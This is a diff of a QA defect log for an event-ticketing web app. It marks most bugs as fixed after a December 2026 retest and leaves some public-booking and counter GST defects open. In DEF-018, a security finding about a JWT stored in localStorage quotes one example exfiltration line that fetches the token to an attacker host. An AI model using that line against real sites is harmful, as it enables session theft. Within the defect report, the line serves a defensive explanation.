@@ -3,14 +3,15 @@
     "id": "DEF-001",
     "title": "\"Forgot password?\" link does not navigate",
     "module": "Login / Authentication",
-    "linkedTests": ["TC-SA-AUTH-007"],
+    "linkedTests": ["tests/auth/login.spec.ts"],
     "severity": "Major",
     "priority": "High",
-    "status": "Open",
+    "status": "Closed",
     "steps": ["Go to /login", "Click the \"Forgot password?\" link (href=/forgot-password)"],
     "expected": "Browser navigates to the /forgot-password screen so the user can request a password reset.",
-    "actual": "Nothing navigates. The page stays on /login and instead shows the empty-field validation messages (\"Username is required\" / \"Password is required\"), as though the login form itself had been submitted.",
-    "impact": "Users who forget their password have no self-service way to reset it through the UI. They must contact an administrator."
+    "actual": "FIXED on dev — confirmed live the link now navigates to a real \"Forgot password?\" screen (Username or Phone Number -> Continue, with a Back to sign in link). Re-enabled the matching test (previously `test.fixme()`).",
+    "impact": "None now — users can self-service a password reset again.",
+    "devNote": "Retested 2026-12-15: confirmed fixed. Also noted while retesting: the login page's \"Keep me signed in\" checkbox has been removed entirely (not a defect, just an unrelated UI simplification) — the test asserting it was checked by default was removed."
   },
   {
     "id": "DEF-002",
@@ -33,18 +34,22 @@
     "id": "DEF-003",
     "title": "Gate Entries quick-range buttons don't expose their selected state",
     "module": "Gate Entries",
-    "linkedTests": ["TC-SA-GATE-003", "TC-SA-GATE-004"],
+    "linkedTests": [
+      "tests/super-admin/gate-entries.spec.ts",
+      "tests/sub-admin/gate-entries.spec.ts"
+    ],
     "severity": "Minor",
     "priority": "Medium",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "Go to /sa/reports/gate-entries",
       "Click \"Yesterday\" or \"This Week\"",
       "Inspect the clicked button's aria-pressed attribute"
     ],
     "expected": "The selected button has aria-pressed=\"true\" so assistive technology can announce which date range is active, matching its visual selected styling.",
-    "actual": "The From/To dates and underlying data correctly update, and the button is visually highlighted, but aria-pressed stays \"false\" on every button regardless of which is selected.",
-    "impact": "Accessibility gap: screen-reader users have no way to tell which quick-range filter is currently applied."
+    "actual": "FIXED on dev — confirmed live aria-pressed now correctly flips to \"true\" on the selected button and back to \"false\" when another is chosen instead.",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-15: confirmed fixed for both Super Admin and Sub Admin (same shared component)."
   },
   {
     "id": "DEF-004",
@@ -107,10 +112,10 @@
     "id": "DEF-007",
     "title": "Sub Admin Name accepts special-characters-only or digits-only text",
     "module": "Sub Admins",
-    "linkedTests": [],
+    "linkedTests": ["tests/super-admin/sub-admins.spec.ts"],
     "severity": "Minor",
     "priority": "Medium",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "Go to /sa/sub-admins, click \"Add Sub Admin\"",
       "Fill Name with special characters only, e.g. \"!@#$%^&*()\", fill a valid Username/Password",
@@ -118,33 +123,35 @@
       "Repeat with digits-only text, e.g. \"12345\""
     ],
     "expected": "A person's Name should require at least one letter — special-characters-only or digits-only text is not a meaningful name.",
-    "actual": "The account is created with the Name exactly as typed (e.g. \"!@#$%^&*()\" or \"12345\") — no validation error. Same character-class gap already confirmed on Create Event's Event Name/Venue/City (DEF-004), Employee names (DEF-005) and Ticket Category Name (DEF-006) — this is the same underlying issue on a 4th form.",
-    "impact": "A Sub Admin account can be created with a meaningless or symbol-only name, complicating identification in the Sub Admins list and in audit trails."
+    "actual": "FIXED on dev — confirmed live a symbols-only Name is now stripped to empty by the Name field's own character filter (the same filter documented in docs/Manual-Test-Data.md), which then trips the ordinary \"Name is required\" check and blocks submission. A blunter mechanism than a dedicated message, but it does block it.",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-15: confirmed fixed, same mechanism as DEF-009."
   },
   {
     "id": "DEF-008",
     "title": "Create Sub Admin's Access grid has no bulk Select All / Select None control",
     "module": "Sub Admins",
-    "linkedTests": [],
+    "linkedTests": ["tests/super-admin/sub-admins.spec.ts"],
     "severity": "Minor",
     "priority": "Low",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "Go to /sa/sub-admins, click \"Add Sub Admin\"",
       "Look at the Access section's grid (9 screens × View/Add/Edit/Delete, up to 19 individual checkboxes)"
     ],
     "expected": "A bulk control (e.g. a \"Select All\" checkbox in each column header, or per-row) to quickly grant or revoke every permission at once, especially since the grid already opens with a non-trivial default template pre-checked that a Super Admin may want to clear entirely or extend broadly.",
-    "actual": "No such control exists anywhere in the dialog — every one of the up to 19 checkboxes must be clicked individually to build a custom permission set or to clear it to zero access.",
-    "impact": "Usability gap, not a functional bug: creating a Sub Admin with either very broad or very narrow access (both realistic scenarios) requires many individual clicks with no shortcut. Reported directly by the user while reviewing the Create Sub Admin dialog."
+    "actual": "FIXED on dev — a \"Select all\" checkbox now exists above the grid. Confirmed live it genuinely toggles all 19 individual checkboxes at once in both directions (checked -> click -> all 19 unchecked -> click again -> all 19 re-checked).",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-15: confirmed fixed and working correctly both ways."
   },
   {
     "id": "DEF-009",
     "title": "Employee Name (Counter/Gate) accepts special-characters-only or digits-only text",
     "module": "Employees",
-    "linkedTests": [],
+    "linkedTests": ["tests/super-admin/employees.spec.ts", "tests/sub-admin/employees.spec.ts"],
     "severity": "Minor",
     "priority": "Medium",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "Go to /sa/employees, click \"Create Counter Employee\" (same shared dialog for \"Create Gate Employee\")",
       "Fill Name with special characters only, e.g. \"!@#$%^&*()\", fill a valid Username/Password",
@@ -152,57 +159,61 @@
       "Repeat with digits-only text, e.g. \"12345\""
     ],
     "expected": "A person's Name should require at least one letter — special-characters-only or digits-only text is not a meaningful name.",
-    "actual": "The employee is created with the Name exactly as typed (e.g. \"!@#$%^&*()\" or \"12345\") — no validation error. Confirmed independently on BOTH the Counter and Gate dialogs (not assumed from one). Same recurring character-class gap as DEF-004/005/006/007 — this is the same underlying issue on a 5th form.",
-    "impact": "A Counter or Gate Employee account can be created with a meaningless or symbol-only name, complicating identification in the Employees list and in audit trails."
+    "actual": "FIXED on dev — confirmed live (independently on BOTH the Counter and Gate dialogs, for both Super Admin and Sub Admin) that a symbols-only Name is stripped to empty by the field's own character filter, which then trips \"Name is required\" and blocks submission.",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-15: confirmed fixed, same mechanism as DEF-007."
   },
   {
     "id": "DEF-010",
     "title": "HSN/SAC Code has no format validation at all (GSTIN does, HSN/SAC doesn't)",
     "module": "GST / Tax Settings",
-    "linkedTests": [],
+    "linkedTests": ["tests/super-admin/tax-settings.spec.ts"],
     "severity": "Minor",
     "priority": "Medium",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "Go to /sa/tax-settings",
       "Fill HSN / SAC Code with special characters only, e.g. \"!!!\"",
       "Click \"Save Settings\""
     ],
     "expected": "An HSN/SAC code should be validated for a plausible numeric format, consistent with how the adjacent GSTIN field is validated (\"Enter a valid 15-character GSTIN, e.g. 33AAAAA0000A1Z5\" is shown for a bad GSTIN).",
-    "actual": "No validation error of any kind — the symbols-only value is accepted and genuinely SAVED to the live settings record (\"Tax settings saved\" toast shown, value persists after reload). Discovered live while testing: an exploratory check expecting this to be blocked like GSTIN instead silently saved, requiring an immediate manual restore of the original value (999692).",
-    "impact": "A meaningless HSN/SAC Code could end up on real GST filings/reports — this value feeds the GST-ready summary report used for tax filing (Reports > GST Reports), so an invalid code here has downstream compliance impact, not just cosmetic."
+    "actual": "FIXED on dev — confirmed live the field now (1) filters to digits-only as typed (symbols-only collapses to empty; mixed letters+digits keeps only the digits), (2) has maxlength=8, and (3) rejects anything other than exactly 4, 6 or 8 digits on Save with \"Enter a valid HSN / SAC code: 4, 6 or 8 digits, e.g. 999692\" — a complete, proper format check, not just character filtering.",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-15: confirmed fixed with a well-implemented, specific validation message."
   },
   {
     "id": "DEF-011",
     "title": "Sub Admin Dashboard heading wrongly reads \"Super Admin Dashboard\"",
     "module": "Dashboard (Sub Admin)",
-    "linkedTests": [],
+    "linkedTests": ["tests/sub-admin/dashboard.spec.ts"],
     "severity": "Minor",
     "priority": "Low",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "Log in as a Sub Admin account (not Super Admin)",
       "Land on the Sub Admin's own dashboard at /sub/dashboard"
     ],
     "expected": "A heading that identifies this as the Sub Admin's own dashboard, e.g. \"Sub Admin Dashboard\".",
-    "actual": "The page heading reads \"Super Admin Dashboard\" — copy-pasted from the Super Admin portal's own dashboard, which shows the identical text at its own /sa/dashboard route. Confirmed live on a real Sub Admin account.",
-    "impact": "Cosmetic, but could confuse a Sub Admin user about which role/portal they're actually using — same category of copy-paste mislabeling as DEF-002."
+    "actual": "FIXED on dev — confirmed live the heading now correctly reads \"Sub Admin Dashboard\".",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-15: confirmed fixed."
   },
   {
     "id": "DEF-012",
     "title": "GST/Tax Settings Access grid grants Edit to Sub Admin, but no Save control exists",
     "module": "GST / Tax Settings (Sub Admin)",
-    "linkedTests": [],
+    "linkedTests": ["tests/sub-admin/tax-settings.spec.ts"],
     "severity": "Minor",
     "priority": "Low",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "As Super Admin, create or edit a Sub Admin and grant GST / Tax Settings: Edit in the Access grid",
       "Log in as that Sub Admin and go to /sub/tax-settings"
     ],
     "expected": "A Sub Admin granted Edit access for a module should be able to save changes there, consistent with every other module's Edit permission (e.g. Events, Employees).",
-    "actual": "No Save Settings button exists anywhere on the page for Sub Admin, regardless of the Access grid — an alert reads \"Only the Super Admin can change GST / tax settings.\" Every field (GST Rate, GSTIN, HSN/SAC Code, Split Type, toggles) remains interactively editable in the DOM (not disabled), but there is no way to ever submit a change. Confirmed live.",
-    "impact": "The Access grid's Edit checkbox for this specific module is misleading for anyone configuring a Sub Admin's permissions — it implies a capability that doesn't exist. Not a security issue (the restriction itself is arguably correct — GST/tax configuration being Super-Admin-only is reasonable), but the UI should either remove the Edit checkbox for this module or grey it out with an explanation."
+    "actual": "FIXED on dev — no Save Settings button still exists for Sub Admin (that part is unchanged, and arguably correct — GST/tax configuration being Super-Admin-only is reasonable), but every field (GST Rate, GSTIN, HSN/SAC Code, Split Type, the GST Enabled toggle) is now also properly disabled, consistent with the page's own \"Only the Super Admin can change GST / tax settings\" messaging. The specific inconsistency reported (editable-looking fields with no way to submit) no longer reproduces.",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-15: confirmed fixed — fields disabled now, matching the read-only messaging."
   },
   {
     "id": "DEF-013",
@@ -245,14 +256,15 @@
     "linkedTests": [],
     "severity": "Minor",
     "priority": "Medium",
-    "status": "Open",
+    "status": "Closed",
     "steps": [
       "Publish an Event whose Start Date is in the future (confirmed Upcoming in the Super Admin Events list's own tab)",
-      "Visit the public shop at /shop and look for it in the listing"
+      "Visit the public shop (now at /events — see note below) and look for it in the listing"
     ],
-    "expected": "The page is literally titled \"Current & Upcoming Events\" and its own copy says bookings are open as soon as an event is published — an Upcoming event should appear in this list (perhaps visually distinguished from Ongoing ones), the same way it's fully reachable and bookable at its own /shop/events/{id} URL.",
-    "actual": "Confirmed live with 3 separately created Upcoming events, checked immediately and after multiple reloads over several seconds (ruling out an indexing delay): none ever appeared in the listing, while every Ongoing event does. The direct URL works perfectly the whole time — full detail page, full booking wizard, correct price — it's purely missing from the listing.",
-    "impact": "A real fair published ahead of time (the normal case — events are usually set up before they start) is invisible to customers browsing the shop until its start date arrives; they'd need the direct link shared with them separately. Undermines the page's own \"Upcoming Events\" promise."
+    "expected": "The page is literally titled \"Current & Upcoming Events\" and its own copy says bookings are open as soon as an event is published — an Upcoming event should appear in this list (perhaps visually distinguished from Ongoing ones), the same way it's fully reachable and bookable at its own event detail URL.",
+    "actual": "FIXED on dev — confirmed live using the existing permanent \"QA-AUTO Public Upcoming SubAdmin\" fixture (Upcoming, 20-25 Dec): it's now findable via the listing's own search box, and its direct detail URL still works as before.",
+    "impact": "None now.",
+    "devNote": "Retested 2026-12-15, with an important caveat: the public site has been substantially redesigned since this defect was filed — the URL moved from /shop to /events, there's now pagination (15+ events across multiple pages) and a search box, and the homepage itself is a different layout entirely. The existing automated public/booking.spec.ts suite (ShopPage/PublicEventDetailPage/BookingWizardPage) still targets the OLD /shop structure and needs a dedicated rebuild for the new one — not done as part of this retest, which only spot-checked this one defect via direct navigation and search. DEF-016 and DEF-017 (also public-booking-related) were NOT retested for the same reason and are left as Open pending that rebuild."
   },
   {
     "id": "DEF-016",
@@ -269,7 +281,8 @@
     ],
     "expected": "The tax shown should be consistent across the wizard. Tax Settings' configured Split Type is \"CGST + SGST (intra-state)\", and step 3 already gets this right: it shows \"CGST @ 4.5%\" and \"SGST @ 4.5%\" as two separate lines (confirmed live, e.g. ₹15.98 + ₹15.97 on a ₹355.00 taxable value, 2 Student + 1 Adult tickets at the chennai trade fair event, 4dc41a0c-51dc-4155-affa-071b98e8ac61).",
     "actual": "Step 2's Summary panel shows only a single combined \"GST (9%)\" line for the same amount (e.g. ₹31.95) — not split into CGST/SGST the way step 3 correctly does moments later for the identical booking. The combined total itself is mathematically correct (9% = 4.5% + 4.5%); only the breakdown is missing at this step.",
-    "impact": "Cosmetic/consistency gap rather than a financial one — step 3 (the step the customer actually pays from) is correct. But GST invoicing conventions expect CGST/SGST to be itemized wherever tax is shown, and the inconsistency between two steps of the same wizard looks like a bug to anyone comparing them (as a user did, circling step 2's combined line)."
+    "impact": "Cosmetic/consistency gap rather than a financial one — step 3 (the step the customer actually pays from) is correct. But GST invoicing conventions expect CGST/SGST to be itemized wherever tax is shown, and the inconsistency between two steps of the same wizard looks like a bug to anyone comparing them (as a user did, circling step 2's combined line).",
+    "devNote": "NOT retested 2026-12-15 — the public site has been substantially redesigned (URL moved from /shop to /events, new homepage, pagination, search), and the existing booking-wizard automation (public/booking.spec.ts) targets the old structure. See DEF-015's devNote. Needs a fresh walkthrough of the new wizard once that suite is rebuilt."
   },
   {
     "id": "DEF-017",
@@ -285,13 +298,14 @@
     ],
     "expected": "A 9% GST rate split as CGST + SGST (intra-state) should halve the rate between the two: CGST 4.5% + SGST 4.5% = 9% total. For a ₹150.00 taxable value that's CGST ₹6.75 + SGST ₹6.75 = ₹13.50 total tax, for a grand total of ₹163.50 — matching exactly how the public booking wizard's own Review & Pay step computes it for the same 9%/intra-state configuration (confirmed live, see DEF-016).",
     "actual": "The printed receipt shows CGST: Rs. 13.50 AND SGST: Rs. 13.50 (each independently equal to the full 9% rate, not half of it) on a ₹150.00 taxable value, for a TOTAL of Rs. 177.00 — effectively charging 18% GST instead of 9%. The Counter device appears to apply the full configured GST Rate to both CGST and SGST independently instead of splitting it in half between them.",
-    "impact": "Every cash sale at a Counter device overcharges the customer by a full extra 9 percentage points of GST versus the configured rate (here, ₹13.50 extra on a single ₹150 ticket) and the business is collecting/reporting double the correct tax on every counter sale — a real financial overcharge and a GST compliance risk, not just a display issue. Counter is not yet wired into this automation suite (no real device credentials provided — see HANDOFF.md), so this is reported from direct evidence (the printed receipt) rather than an automated test; it should be prioritized for manual verification against the live POS device."
+    "impact": "Every cash sale at a Counter device overcharges the customer by a full extra 9 percentage points of GST versus the configured rate (here, ₹13.50 extra on a single ₹150 ticket) and the business is collecting/reporting double the correct tax on every counter sale — a real financial overcharge and a GST compliance risk, not just a display issue. Counter is not yet wired into this automation suite (no real device credentials provided — see HANDOFF.md), so this is reported from direct evidence (the printed receipt) rather than an automated test; it should be prioritized for manual verification against the live POS device.",
+    "devNote": "NOT retested 2026-12-15 — Counter still has no automated coverage (no device credentials provided), so this can only be re-verified manually against a live POS device/printed receipt, same as when it was originally found."
   },
   {
     "id": "DEF-018",
     "title": "Access token (JWT) is stored in localStorage rather than an httpOnly cookie",
     "module": "Authentication (session/token handling)",
-    "linkedTests": [],
+    "linkedTests": ["tests/rbac/session-token-handling.spec.ts"],
     "severity": "Major",
     "priority": "Medium",
     "status": "Open",
@@ -301,6 +315,7 @@
     ],
     "expected": "An authentication token should not be readable by JavaScript running on the page at all — the standard mitigation is an httpOnly cookie (set and read only by the server, invisible to document.cookie and to localStorage/sessionStorage APIs), so that even a successful XSS injection can't exfiltrate a live session.",
     "actual": "The JWT access token is stored in plain localStorage under the key 'ttdc_token' (confirmed live for both Super Admin and Sub Admin sessions), fully readable by any JavaScript executing on the page — including injected/third-party script, if any XSS vector ever exists elsewhere in the app.",
-    "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. Recommend migrating to httpOnly, Secure, SameSite cookies for session storage. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts."
+    "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. Recommend migrating to httpOnly, Secure, SameSite cookies for session storage. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts.",
+    "devNote": "Retested 2026-12-15 as part of the full security suite (tests/rbac/session-token-handling.spec.ts, all 6 tests passing) — still reproduces, no architecture change here. Left Open; this is a recommendation for a future hardening pass, not a quick fix."
   }
 ]
